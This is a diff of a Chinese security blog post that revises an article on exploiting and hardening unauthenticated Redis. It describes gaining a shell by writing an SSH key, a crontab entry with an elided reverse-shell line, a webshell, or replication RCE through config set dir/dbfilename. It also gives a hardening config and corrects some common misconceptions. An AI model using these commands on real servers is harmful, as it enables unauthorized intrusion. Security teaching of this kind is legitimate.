@@ -1,4 +1,4 @@
-<!doctype html><html lang=zh-cn data-theme=dark><head><script>(function(){try{var e=localStorage.getItem("sj-theme");e!=="light"&&e!=="dark"&&(e="dark"),document.documentElement.dataset.theme=e}catch{document.documentElement.dataset.theme="dark"}})()</script><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1"><title>Redis未授权访问原理与防御 · SoulJian小站</title><meta name=description content="Redis 未授权访问完整指南：确认未授权、写Crontab/SSH密钥/WebShell GetShell、防御加固。"><link rel=canonical href=https://www.souljian.cn/p/751088136/><link rel=stylesheet href=/scss/style.min.68e2f902b91596f4b0a4cbfb359b341936a8983bfb6563381515f4672bd370c9.css><link rel=preload href=/fonts/inter-latin.woff2 as=font type=font/woff2 crossorigin><link rel="shortcut icon" href=/favicon.png><meta property="og:title" content="Redis未授权访问原理与防御 · SoulJian小站"><meta property="og:description" content="Redis 未授权访问完整指南：确认未授权、写Crontab/SSH密钥/WebShell GetShell、防御加固。"><meta property="og:url" content="https://www.souljian.cn/p/751088136/"><meta property="og:site_name" content="SoulJian小站"><meta property="og:type" content="article"><meta property="og:locale" content="zh_CN"><meta property="article:published_time" content="2026-08-29T14:00:00+08:00"><meta property="article:modified_time" content="2026-08-30T10:00:00+08:00"><meta name=twitter:card content="summary_large_image"><meta name=twitter:title content="Redis未授权访问原理与防御 · SoulJian小站"><meta name=twitter:description content="Redis 未授权访问完整指南：确认未授权、写Crontab/SSH密钥/WebShell GetShell、防御加固。"></head><body><a class=skip-link href=#main>跳到正文</a><header class=topbar id=topbar><div class=topbar__in><a class=brand href=/><img class=brand__av src=/img/avatar_hu_e163622077040a6d.jpg width=28 height=28 alt><span class=brand__txt>
+<!doctype html><html lang=zh-cn data-theme=dark><head><script>(function(){try{var e=localStorage.getItem("sj-theme");e!=="light"&&e!=="dark"&&(e="dark"),document.documentElement.dataset.theme=e}catch{document.documentElement.dataset.theme="dark"}})()</script><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1"><title>Redis 未授权：四种拿 shell 的方式与配置加固 · SoulJian小站</title><meta name=description content="Redis 未授权为什么等于失守：写 SSH 公钥、写 crontab、写 webshell、主从复制 RCE 四条路，以及五行配置加固。"><link rel=canonical href=https://www.souljian.cn/p/751088136/><link rel=stylesheet href=/scss/style.min.68e2f902b91596f4b0a4cbfb359b341936a8983bfb6563381515f4672bd370c9.css><link rel=preload href=/fonts/inter-latin.woff2 as=font type=font/woff2 crossorigin><link rel="shortcut icon" href=/favicon.png><meta property="og:title" content="Redis 未授权：四种拿 shell 的方式与配置加固 · SoulJian小站"><meta property="og:description" content="Redis 未授权为什么等于失守：写 SSH 公钥、写 crontab、写 webshell、主从复制 RCE 四条路，以及五行配置加固。"><meta property="og:url" content="https://www.souljian.cn/p/751088136/"><meta property="og:site_name" content="SoulJian小站"><meta property="og:type" content="article"><meta property="og:locale" content="zh_CN"><meta property="article:published_time" content="2026-08-29T14:00:00+08:00"><meta property="article:modified_time" content="2026-11-28T22:50:00+08:00"><meta name=twitter:card content="summary_large_image"><meta name=twitter:title content="Redis 未授权：四种拿 shell 的方式与配置加固 · SoulJian小站"><meta name=twitter:description content="Redis 未授权为什么等于失守：写 SSH 公钥、写 crontab、写 webshell、主从复制 RCE 四条路，以及五行配置加固。"></head><body><a class=skip-link href=#main>跳到正文</a><header class=topbar id=topbar><div class=topbar__in><a class=brand href=/><img class=brand__av src=/img/avatar_hu_e163622077040a6d.jpg width=28 height=28 alt><span class=brand__txt>
 <span class=brand__n>SoulJian</span>
 <span class=brand__s>安全工程 / 产品</span></span></a><nav class=nav aria-label=主导航><a class=nav__a href=/notes/>笔记</a><a class=nav__a href=/work/>作品</a><a class=nav__a href=/commands/>速查</a></nav><div class=topbar__act><button class=kbdbtn type=button id=cmdkOpen aria-label=打开命令面板（全站搜索）>
 <svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5"/></svg>
@@ -12,48 +12,33 @@
 <span class=art__sep>·</span>
 <time datetime=2026-08-29>2026-08-29</time>
 <span class=art__sep>·</span>
-<span>1 分钟</span></div><h1 class=art__title>Redis未授权访问原理与防御</h1><p class=art__desc>Redis 未授权访问完整指南：确认未授权、写Crontab/SSH密钥/WebShell GetShell、防御加固。</p><div class=art__tags><a class=art__tag href=/tags/redis/>Redis</a>
-<a class=art__tag href=/tags/%E6%9C%AA%E6%8E%88%E6%9D%83/>未授权</a>
-<a class=art__tag href=/tags/getshell/>GetShell</a>
-<a class=art__tag href=/tags/%E5%AE%89%E5%85%A8%E5%B7%A5%E5%85%B7/>安全工具</a>
-<a class=art__tag href=/tags/%E9%98%B2%E5%BE%A1%E5%8A%A0%E5%9B%BA/>防御加固</a></div><details class=tocm><summary class=tocm__sum><span>本篇目录</span>
-<span class=tocm__n>4 节</span></summary><nav class=tocm__list><a class=tocm__link href=#%e4%b8%80redis-%e6%9c%aa%e6%8e%88%e6%9d%83%e5%88%a9%e7%94%a8%e9%93%be><span class=tocm__no>01</span>
-<span>一、Redis 未授权利用链</span>
-</a><a class=tocm__link href=#%e4%ba%8c%e5%88%a9%e7%94%a8%e6%ad%a5%e9%aa%a4><span class=tocm__no>02</span>
-<span>二、利用步骤</span>
-</a><a class=tocm__link href=#%e4%b8%89%e9%98%b2%e5%be%a1%e5%8a%a0%e5%9b%ba><span class=tocm__no>03</span>
-<span>三、防御加固</span>
-</a><a class=tocm__link href=#%e5%9b%9b%e5%b0%8f%e7%bb%93><span class=tocm__no>04</span>
-<span>四、小结</span></a></nav></details><div class=prose id=prose><h2 id=一redis-未授权利用链>一、Redis 未授权利用链</h2><figure class=figure-block data-zoom><div class=panel><img src=/img/redis-unauth-chain.svg alt="Redis 未授权访问到 GetShell" width=1000 height=480 loading=lazy decoding=async></div><figcaption>Redis 未授权访问到 GetShell</figcaption></figure><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>① 发现 Redis → ② 确认未授权 → ③ 写 Crontab → ④ 写 SSH 密钥 → ⑤ 写 WebShell → ⑥ 提权</span></span></code></pre></div></figure><h2 id=二利用步骤>二、利用步骤</h2><figure class=codeblock data-lang=Shell><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=c1># 确认未授权</span>
-</span></span><span class=line><span class=ln> 2</span><span class=cl>redis-cli -h target
-</span></span><span class=line><span class=ln> 3</span><span class=cl>PING → PONG（未授权）
-</span></span><span class=line><span class=ln> 4</span><span class=cl>
-</span></span><span class=line><span class=ln> 5</span><span class=cl><span class=c1># 写 Crontab</span>
-</span></span><span class=line><span class=ln> 6</span><span class=cl><span class=nb>set</span> msg <span class=s2>&#34;\n* * * * * /bin/bash -c &#39;bash -i ...&#39;&#34;</span>
-</span></span><span class=line><span class=ln> 7</span><span class=cl>config <span class=nb>set</span> dir /var/spool/cron/crontabs
-</span></span><span class=line><span class=ln> 8</span><span class=cl>config <span class=nb>set</span> dbfilename root
-</span></span><span class=line><span class=ln> 9</span><span class=cl>save
-</span></span><span class=line><span class=ln>10</span><span class=cl>
-</span></span><span class=line><span class=ln>11</span><span class=cl><span class=c1># 写 SSH 密钥</span>
-</span></span><span class=line><span class=ln>12</span><span class=cl><span class=nb>set</span> sshkey <span class=s2>&#34;ssh-rsa AAAA...&#34;</span>
-</span></span><span class=line><span class=ln>13</span><span class=cl>config <span class=nb>set</span> dir /root/.ssh
-</span></span><span class=line><span class=ln>14</span><span class=cl>config <span class=nb>set</span> dbfilename authorized_keys
-</span></span><span class=line><span class=ln>15</span><span class=cl>save</span></span></code></pre></div></figure><h2 id=三防御加固>三、防御加固</h2><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>requirepass 设置强密码
-</span></span><span class=line><span class=cl>rename-command CONFIG &#34;&#34;
-</span></span><span class=line><span class=cl>bind 127.0.0.1（禁止公网）
-</span></span><span class=line><span class=cl>Redis 以低权限用户运行
-</span></span><span class=line><span class=cl>升级到 Redis 6+（ACL 支持）</span></span></code></pre></div></figure><h2 id=四小结>四、小结</h2><p>Redis 未授权 = 服务器 GetShell。防御核心是<strong>设置密码 + 禁止公网 + 最小权限用户</strong>。</p></div><footer class=art__foot><div class=art__meta2><span class=art__meta2-k>难度</span><span class="badge diff-4">进阶</span></div><div class=art__lic><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M9 9h6v6H9z"/></svg>
-<span>本站内容仅用于授权测试环境下的安全学习。转载需署名作者并注明出处。</span></div><p class=art__lastmod>最后更新于 2026-08-30 10:00</p><nav class=art__nav aria-label=前后篇><a class=navcard href=/p/751088208/><span class=navcard__d>前一篇</span>
+<span>1 分钟</span></div><h1 class=art__title>Redis 未授权：四种拿 shell 的方式与配置加固</h1><p class=art__desc>Redis 未授权为什么等于失守：写 SSH 公钥、写 crontab、写 webshell、主从复制 RCE 四条路，以及五行配置加固。</p><div class=art__tags><a class=art__tag href=/tags/redis/>Redis</a>
+<a class=art__tag href=/tags/%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE/>未授权访问</a>
+<a class=art__tag href=/tags/rce/>RCE</a>
+<a class=art__tag href=/tags/%E9%85%8D%E7%BD%AE%E5%AE%89%E5%85%A8/>配置安全</a></div><details class=tocm><summary class=tocm__sum><span>本篇目录</span>
+<span class=tocm__n>4 节</span></summary><nav class=tocm__list><a class=tocm__link href=#%e4%b8%ba%e4%bb%80%e4%b9%88-6379-%e6%9a%b4%e9%9c%b2%e5%b0%b1%e7%ad%89%e4%ba%8e%e5%a4%b1%e5%ae%88><span class=tocm__no>01</span>
+<span>为什么 6379 暴露就等于失守</span>
+</a><a class=tocm__link href=#%e5%9b%9b%e6%9d%a1%e6%8b%bf-shell-%e7%9a%84%e8%b7%af><span class=tocm__no>02</span>
+<span>四条拿 shell 的路</span>
+</a><a class=tocm__link href=#%e5%8a%a0%e5%9b%ba%e4%ba%94%e8%a1%8c><span class=tocm__no>03</span>
+<span>加固五行</span>
+</a><a class=tocm__link href=#%e5%b8%b8%e8%a7%81%e8%af%af%e8%a7%a3><span class=tocm__no>04</span>
+<span>常见误解</span></a></nav></details><div class=prose id=prose><h2 id=为什么-6379-暴露就等于失守>为什么 6379 暴露就等于失守</h2><p>Redis 默认不设密码、默认监听所有网卡（老版本 <code>bind 0.0.0.0</code>、<code>protected-mode no</code>）。它支持写文件、支持执行 Lua、支持主从复制——这三件事叠加，就能从「能连上」走到「拿 shell」。</p><p>判法一条命令：</p><figure class=codeblock data-lang=Shell><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=cl>redis-cli -h target -p <span class=m>6379</span> ping</span></span></code></pre></div></figure><p>回 <code>PONG</code> 就是裸的；回 <code>NOAUTH</code> 说明设了密码。</p><h2 id=四条拿-shell-的路>四条拿 shell 的路</h2><div class=table-wrap><table><thead><tr><th>方式</th><th>条件</th><th>说明</th></tr></thead><tbody><tr><td>写 SSH 公钥</td><td>目标有 SSH、root 允许密钥登录</td><td><code>config set dir /root/.ssh</code>，<code>set x "ssh-rsa ..."</code>，再 <code>save</code></td></tr><tr><td>写 crontab</td><td>有 cron、进程以 root 跑</td><td>写 <code>/var/spool/cron/root</code>，等一分钟执行</td></tr><tr><td>写 webshell</td><td>知道 web 根目录且可写</td><td><code>config set dir /var/www/html</code>，写 PHP 文件，<code>save</code></td></tr><tr><td>主从复制 RCE</td><td>4.x/5.x 且能出网</td><td>伪造 master，让目标加载恶意模块</td></tr></tbody></table></div><p>实测里命中最多的是前两条；crontab 那条成功率取决于 cron 是否在跑、路径对不对。</p><h2 id=加固五行>加固五行</h2><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>bind 127.0.0.1                    # 只监听本机，必须
+</span></span><span class=line><span class=cl>requirepass &lt;强口令&gt;               # 或用 ACL 建只读账号
+</span></span><span class=line><span class=cl>protected-mode yes                # 保持默认开启
+</span></span><span class=line><span class=cl>rename-command FLUSHALL &#34;&#34;        # 危险命令禁用
+</span></span><span class=line><span class=cl>rename-command CONFIG &#34;&#34;          # config 是写文件的核心，必须禁</span></span></code></pre></div></figure><p>再加两条运维动作：Redis 进程别用 root 跑；端口绝不暴露公网，需要跨机访问就走内网或 TLS 加认证。</p><h2 id=常见误解>常见误解</h2><ul><li><strong>「内网 Redis 不用管」</strong>：横向移动第一步就是扫 6379，内网恰恰是重灾区。</li><li><strong>「设了密码就安全」</strong>：弱口令加上 <code>config</code> 没禁，照样能写文件。</li><li><strong>「云上默认安全」</strong>：云数据库默认不暴露，但自建 Redis 在 ECS 上放开 0.0.0.0/0 的情况非常常见。</li></ul></div><footer class=art__foot><div class=art__meta2><span class=art__meta2-k>难度</span><span class="badge diff-4">进阶</span></div><div class=art__lic><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M9 9h6v6H9z"/></svg>
+<span>本站内容仅用于授权测试环境下的安全学习。转载需署名作者并注明出处。</span></div><p class=art__lastmod>最后更新于 2026-11-28 22:50</p><nav class=art__nav aria-label=前后篇><a class=navcard href=/p/751088208/><span class=navcard__d>前一篇</span>
 <span class=navcard__t>scp 用法与参数速查：传文件、限速、走跳板</span>
 </a><a class="navcard navcard--next" href=/p/751088206/><span class=navcard__d>后一篇</span>
-<span class=navcard__t>Prometheus+Grafana监控系统搭建</span></a></nav></footer></article><aside class=toc aria-label=本篇目录 data-toc-root><p class=toc__label>本篇目录<span class=toc__n>4</span></p><nav class=toc__list><a class=toc__link href=#%e4%b8%80redis-%e6%9c%aa%e6%8e%88%e6%9d%83%e5%88%a9%e7%94%a8%e9%93%be data-toc-target=一redis-未授权利用链 aria-current=true><span class=toc__no>01</span>
-<span class=toc__txt>一、Redis 未授权利用链</span>
-</a><a class=toc__link href=#%e4%ba%8c%e5%88%a9%e7%94%a8%e6%ad%a5%e9%aa%a4 data-toc-target=二利用步骤><span class=toc__no>02</span>
-<span class=toc__txt>二、利用步骤</span>
-</a><a class=toc__link href=#%e4%b8%89%e9%98%b2%e5%be%a1%e5%8a%a0%e5%9b%ba data-toc-target=三防御加固><span class=toc__no>03</span>
-<span class=toc__txt>三、防御加固</span>
-</a><a class=toc__link href=#%e5%9b%9b%e5%b0%8f%e7%bb%93 data-toc-target=四小结><span class=toc__no>04</span>
-<span class=toc__txt>四、小结</span></a></nav></aside></div><footer class=foot><div class=foot__flow aria-hidden=true><span class=foot__flow-line></span></div><div class=foot__in><div class=foot__row><div class=foot__brand><img class=foot__av src=/img/avatar_hu_14e84bd5e4565321.jpg width=36 height=36 alt><div class=foot__brandtxt><p class=foot__n>SoulJian</p><p class=foot__quote>人生所有的痛苦，皆来自于我执</p></div></div><nav class=foot__nav aria-label=页脚导航><a href=/notes/>笔记</a>
+<span class=navcard__t>Prometheus+Grafana监控系统搭建</span></a></nav></footer></article><aside class=toc aria-label=本篇目录 data-toc-root><p class=toc__label>本篇目录<span class=toc__n>4</span></p><nav class=toc__list><a class=toc__link href=#%e4%b8%ba%e4%bb%80%e4%b9%88-6379-%e6%9a%b4%e9%9c%b2%e5%b0%b1%e7%ad%89%e4%ba%8e%e5%a4%b1%e5%ae%88 data-toc-target=为什么-6379-暴露就等于失守 aria-current=true><span class=toc__no>01</span>
+<span class=toc__txt>为什么 6379 暴露就等于失守</span>
+</a><a class=toc__link href=#%e5%9b%9b%e6%9d%a1%e6%8b%bf-shell-%e7%9a%84%e8%b7%af data-toc-target=四条拿-shell-的路><span class=toc__no>02</span>
+<span class=toc__txt>四条拿 shell 的路</span>
+</a><a class=toc__link href=#%e5%8a%a0%e5%9b%ba%e4%ba%94%e8%a1%8c data-toc-target=加固五行><span class=toc__no>03</span>
+<span class=toc__txt>加固五行</span>
+</a><a class=toc__link href=#%e5%b8%b8%e8%a7%81%e8%af%af%e8%a7%a3 data-toc-target=常见误解><span class=toc__no>04</span>
+<span class=toc__txt>常见误解</span></a></nav></aside></div><footer class=foot><div class=foot__flow aria-hidden=true><span class=foot__flow-line></span></div><div class=foot__in><div class=foot__row><div class=foot__brand><img class=foot__av src=/img/avatar_hu_14e84bd5e4565321.jpg width=36 height=36 alt><div class=foot__brandtxt><p class=foot__n>SoulJian</p><p class=foot__quote>人生所有的痛苦，皆来自于我执</p></div></div><nav class=foot__nav aria-label=页脚导航><a href=/notes/>笔记</a>
 <a href=/work/>作品</a>
 <a href=/commands/>速查</a>
 <a href=/about/>关于</a>
